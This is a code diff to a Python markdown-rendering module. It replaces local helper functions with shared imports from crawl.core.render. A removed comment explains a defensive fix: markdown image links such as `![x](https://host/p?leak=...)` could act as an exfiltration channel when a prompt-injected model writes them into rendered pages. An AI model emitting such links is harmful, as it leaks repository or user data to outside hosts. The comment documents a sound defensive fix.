@@ -12,52 +12,17 @@ friendly ```mermaid diagrams and code blocks the prompts produce.
 """
 import html as _html
 import math as _math
-import re
 
-from crawl.core.render import md_heading, markdown_parser
+# The markdown helpers are core.render's own, with images off there for
+# every page (coderay-q2r.53); kept as one copy (coderay-q2r.45).
+from crawl.core.render import esc as _esc, md, md_heading, md_rich
 from crawl.core.theme import DARK_TOKENS, HEAD_ASSETS, TOKENS
-
-from markdown_it import MarkdownIt
-
-# coderay-q2r.53: image syntax is off. `![x](https://host/p?leak=...)` became a
-# live <img> that fires on page open, an egress channel from repo text via
-# a prompt-injected model. html=False does not cover it.
-_MD = markdown_parser()
-
-
-def md(text):
-    """Inline markdown for a short string; strips the wrapping <p>."""
-    if text is None:
-        return ""
-    out = _MD.render(str(text).strip()).strip()
-    if out.startswith("<p>") and out.endswith("</p>") and out.count("<p>") == 1:
-        return out[3:-4]
-    return out
-
-
-def _mermaidize(rendered_html):
-    """markdown-it emits ```mermaid as <pre><code class="language-mermaid">…; the
-    Mermaid script wants <pre class="mermaid">…. Rewrite it."""
-    return re.sub(
-        r'<pre><code class="language-mermaid">(.*?)</code></pre>',
-        lambda m: f'<pre class="mermaid">{m.group(1)}</pre>',
-        rendered_html, flags=re.DOTALL,
-    )
-
-
-def md_rich(text):
-    """Full markdown to HTML, with ```mermaid fences rewired for the Mermaid JS."""
-    return _mermaidize(_MD.render(str(text or "").strip()))
 
 
 def _mermaid_block(source):
     """Wrap raw Mermaid source (from the era `diagram` field) for the Mermaid JS."""
     src = str(source or "").strip()
     return f'<pre class="mermaid">{_html.escape(src)}</pre>' if src else ""
-
-
-def _esc(s):
-    return _html.escape(str(s).strip())
 
 
 def _pct_num(v):
